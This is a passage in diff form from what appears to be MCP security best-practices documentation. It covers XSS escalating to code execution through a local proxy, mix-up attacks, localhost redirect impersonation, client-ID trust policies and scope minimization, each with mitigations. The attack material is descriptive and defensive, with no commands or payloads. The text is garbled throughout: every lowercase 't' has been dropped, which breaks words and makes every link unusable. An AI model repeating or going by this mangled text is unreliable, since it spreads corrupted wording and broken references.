+1. A acker achieves XSS or o her clien -side code execu ion (e.g., hrough OAu h URL vulnerabili ies)
+2. Using he a ack vec or above, he malicious ac or accesses he MCP proxy au hen ica ion oken es ablished be ween he clien and he proxy from he clien 's environmen 
+3. Malicious ac or makes au hen ica ed reques s o he local MCP proxy service
+4. Proxy spawns arbi rary commands via he `s dio` ranspor (believing hey are legi ima e MCP server commands)
+5. A acker achieves Remo e Code Execu ion wi h user privileges
+
+#### Risks
+
+* **Privilege Escala ion**. Web-based vulnerabili ies (XSS) can escala e o arbi rary code execu ion on he hos sys em hrough proxy command execu ion
+* **Au hen ica ion Bypass**. S olen proxy au hen ica ion okens allow unau horized access o s dio process spawning capabili ies
+* **Sys em Compromise**. A ackers can execu e any command ha he MCP proxy process has privileges o run
+
+#### Mi iga ion
+
+The primary defense is o preven classes of vulnerabili ies ha enable his a ack vec or:
+
+* Implemen he mi iga ions described in [OAu h Au horiza ion URL Valida ion](#oau h-au horiza ion-url-valida ion)
+* Use Con en Securi y Policy (CSP) o preven JavaScrip execu ion from un rus ed sources
+* Valida e and sani ize all inpu from MCP servers before processing
+
+Since XSS fundamen ally compromises he clien 's securi y con ex , focus on limi ing he damage:
+
+**s dio Transpor Res ric ions**
+
+MCP proxy services **SHOULD** implemen addi ional securi y con rols for `s dio` ranspor :
+
+* Implemen sandboxing or con aineriza ion for spawned processes
+* Res ric file sys em access for spawned MCP servers
+* Log all `s dio` ranspor usage for securi y moni oring
+* Require addi ional au horiza ion for po en ially dangerous commands
+
+**Clien -Side Pro ec ions**
+
+MCP clien s **SHOULD** implemen defense-in-dep h measures:
+
+* Isola e proxy communica ion in a separa e securi y con ex when possible
+* Use principle of leas privilege for proxy process permissions
+* Implemen process-level sandboxing for he proxy service i self
+* Consider running he proxy in a con ainer or res ric ed environmen 
+
+### Mix-Up A acks
+
+#### A ack Descrip ion
+
+An MCP clien ypically in erac s wi h many au horiza ion servers
+over i s life ime. An a acker ha con rols one of hose
+au horiza ion servers may a emp o have he clien send i an
+au horiza ion code or oken issued by a differen , hones 
+au horiza ion server (a mix-up a ack, described in
+[RFC9207 Sec ion 1](h ps://da a racker.ie f.org/doc/h ml/rfc9207#sec ion-1)).
+
+#### Mi iga ion
+
+[Au horiza ion Response Valida ion](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion.md#au horiza ion-response-valida ion)
+mi iga es his by binding he response o he au horiza ion server
+ he clien recorded before redirec ing, so he au horiza ion code
+canno be redeemed a an unin ended oken endpoin . PKCE alone does
+no preven his a ack because he clien ransmi s he
+`code_verifier` o he a acker's oken endpoin . Resource indica ors
+do no help when he a acker's au horiza ion server is in ercep ing
+reques s before hey hi he hones au horiza ion server. This
+mi iga ion depends on hones au horiza ion servers emi ing `iss`; i 
+provides no pro ec ion agains an hones server ha does no .
+
+### Localhos Redirec URI Impersona ion
+
+Na ive and locally-running MCP clien s commonly use `localhos `
+redirec URIs. When clien s iden ify hemselves wi h
+[Clien ID Me ada a Documen s](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/clien -regis ra ion.md#clien -id-me ada a-documen s),
+ he me ada a documen proves con rol of a domain, bu i canno prove
+which local process is lis ening on a `localhos ` redirec URI.
+
+#### A ack Descrip ion
+
+An a acker can claim o be any clien by:
+
+1. Providing he legi ima e clien 's me ada a URL as heir `clien _id`
+2. Binding o any `localhos ` por , and providing ha address as
+ he redirec _uri
+3. Receiving he au horiza ion code via he redirec when he user
+ approves
+
+The server will see he legi ima e clien 's me ada a documen and he
+user will see he legi ima e clien 's name, making a ack de ec ion
+difficul .
+
+#### Mi iga ion
+
+See
+[Localhos Redirec URI Risks](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/securi y-considera ions.md#localhos -redirec -uri-risks)
+in he au horiza ion specifica ion for he coun ermeasures expec ed
+of au horiza ion servers, including displaying addi ional warnings for
+`localhos `-only redirec URIs and clearly displaying he redirec URI
+hos name during au horiza ion.
+
+### CIMD Trus Policies
+
+Au horiza ion servers ha accep 
+[Clien ID Me ada a Documen s](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/clien -regis ra ion.md#clien -id-me ada a-documen s)
+can apply domain-based rus policies o decide which URL-based
+clien IDs o accep :
+
+* Allowlis s for rus ed domains (for pro ec ed servers)
+* Accep any HTTPS `clien _id` (for open servers)
+* Repu a ion checks for unknown domains
+* Res ric ions based on domain age or cer ifica e valida ion
+* Display he CIMD and o her associa ed clien hos names prominen ly
+ o preven phishing
+
+Servers main ain full con rol over heir access policies. See
+[Trus Policies](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion/securi y-considera ions.md# rus -policies)
+in he au horiza ion specifica ion, along wi h
+[Sec ion 6.4](h ps://www.ie f.org/archive/id/draf -ie f-oau h-clien -id-me ada a-documen -00.h ml#sec ion-6.4)
+and
+[Sec ion 6.8](h ps://www.ie f.org/archive/id/draf -ie f-oau h-clien -id-me ada a-documen -00.h ml#sec ion-6.8)
+of he Clien ID Me ada a Documen specifica ion, for more de ails.
+
+### Scope Minimiza ion
+
+Poor scope design increases oken compromise impac , eleva es user
+fric ion, and obscures audi rails.
+
+#### A ack Descrip ion
+
+An a acker ob ains (via log leakage, memory scraping, or local
+in ercep ion) an access oken carrying broad scopes (`files:*`, `db:*`,
+`admin:*`) ha were gran ed up fron because he MCP server exposed
+every scope in `scopes_suppor ed` and he clien reques ed hem all.
+The oken enables la eral da a access, privilege chaining, and difficul 
+revoca ion wi hou re-consen ing he en ire surface.
+
+#### Risks
+
+* Expanded blas radius: s olen broad oken enables unrela ed
+ ool/resource access
+* Higher fric ion on revoca ion: revoking a max-privilege oken disrup s
+ all workflows
+* Audi noise: single omnibus scope masks user in en per opera ion
+* Privilege chaining: a acker can immedia ely invoke high-risk ools
+ wi hou fur her eleva ion promp s
+* Consen abandonmen : users decline dialogs lis ing excessive scopes
+* Scope infla ion blindness: lack of me rics makes over-broad reques s
+ normalised
+
+#### Mi iga ion
+
+Implemen a progressive, leas -privilege scope model:
+
+* Minimal ini ial scope se (e.g., `mcp: ools-basic`) con aining only
+ low-risk discovery/read opera ions
+* Incremen al eleva ion via arge ed `WWW-Au hen ica e` `scope="..."`
+ challenges when privileged opera ions are firs a emp ed
+* Down-scoping olerance: server should accep reduced scope okens;
+ au h server MAY issue a subse of reques ed scopes
+
+Server guidance:
+
+* Emi precise scope challenges; avoid re urning he full ca alog
+* Log eleva ion even s (scope reques ed, gran ed subse ) wi h
+ correla ion IDs
+
+Servers have flexibili y in de ermining which scopes o include:
+
+* **Minimum approach**: Include only he scopes required for he
+ specific opera ion ha riggered he error.
+* **Recommended approach**: Include he scopes required for he
+ curren opera ion along wi h rela ed scopes ha commonly work
+ oge her, o reduce he number of s ep-up au horiza ion rounds.
+* **Ex ended approach**: Include he scopes required for he
+ curren opera ion, rela ed scopes, and any o her scopes he
+ server an icipa es he clien may need in he near fu ure.
+
+The choice depends on he server's assessmen of user experience impac and au horiza ion fric ion.
+
+Clien guidance:
+
+* Begin wi h only baseline scopes (or hose specified by ini ial
+ `WWW-Au hen ica e`)
+* Cache recen failures o avoid repea ed eleva ion loops for denied
+ scopes
+
+When he ini ial `WWW-Au hen ica e` challenge carries no `scope`
+parame er, he
+[Scope Selec ion S ra egy](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion.md#scope-selec ion-s ra egy)
+direc s clien s o fall back o reques ing all scopes lis ed in
+`scopes_suppor ed`. This approach accommoda es he general-purpose
+na ure of MCP clien s, which ypically lack domain-specific knowledge
+ o make informed decisions abou individual scope selec ion.
+Reques ing all available scopes allows he au horiza ion server and
+end-user o de ermine appropria e permissions during he consen 
+process, minimizing user fric ion while following he principle of
+leas privilege.
+
+> [!NOTE]
+>
+> Scope accumula ion across opera ions is a clien -side responsibili y. Clien s
+> **SHOULD** compu e he union of previously reques ed scopes and newly
+> challenged scopes when ini ia ing re-au horiza ion, as described in [S ep-Up
+> Au horiza ion
+> Flow](h ps://modelcon ex pro ocol.io/specifica ion/2026-07-28/basic/au horiza ion.md#s ep-up-au horiza ion-flow).
+> This allows servers o remain s a eless wi h respec o clien scope se s
+> while ensuring clien s do no lose previously gran ed permissions.
+
+> [!NOTE]
+>
+> **Hierarchical scopes**: Some au horiza ion servers define scope hierarchies
+> where a broader scope implies narrower ones (for example, an `admin` scope
+> ha subsumes `read`). When accumula ing scopes, he clien 's union may
+> con ain seman ically redundan en ries. For example, a oken previously
+> gran ed a broad scope may be challenged wi h a narrower one i already
+> implies. Clien s need no deduplica e hierarchically; au horiza ion servers
+> ypically normalize such redundancy during oken issuance. Servers, for heir
+> par , mus accoun for hierarchy when deciding whe her a oken is sufficien 
+> for an opera ion, bu his does no affec he scopes hey emi in a
+> challenge.
+
+#### Common Mis akes
+
+* Publishing all possible scopes in `scopes_suppor ed`
+* Using wildcard or omnibus scopes (`*`, `all`, `full-access`)
+* Bundling unrela ed privileges o preemp fu ure promp s
+* Re urning en ire scope ca alog in every challenge
+* Silen scope seman ic changes wi hou versioning
+* Trea ing claimed scopes in oken as sufficien wi hou server-side
+ au horiza ion logic
+
+Proper minimiza ion cons rains compromise impac , improves audi 
+clari y, and reduces consen churn.
+
+
+This documen a ion is buil and hos ed on [Min lify](h ps://min lify.com), a developer documen a ion pla form.
